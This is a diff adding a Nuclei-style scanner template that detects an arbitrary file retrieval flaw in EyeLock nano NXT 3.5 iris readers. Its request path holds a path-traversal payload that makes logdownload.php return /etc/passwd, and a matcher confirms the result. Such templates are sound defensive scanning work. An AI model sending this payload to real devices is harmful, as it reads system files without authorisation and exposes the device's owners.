@@ -1,0 +1,28 @@
+id: eyelock-nano-lfd
+name: EyeLock nano NXT 3.5 - Arbitrary File Retrieval
+author: geeknik
+severity: high
+description: EyeLock nano NXT suffers from a file retrieval vulnerability when input passed through the 'path' parameter to 'logdownload.php' script is not properly verified before being used to read files. This can be exploited to disclose contents of files from local resources.
+tags:
+- iot
+- lfi
+- eyelock
+- vuln
+- nuclei
+references:
+- https://www.zeroscience.mk/codes/eyelock_lfd.txt
+info:
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /scripts/logdownload.php?dlfilename=juicyinfo.txt&path=../../../../../../../../etc/passwd
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: regex
+    regex:
+    - (?-ms:root:[x*]:0:0:)
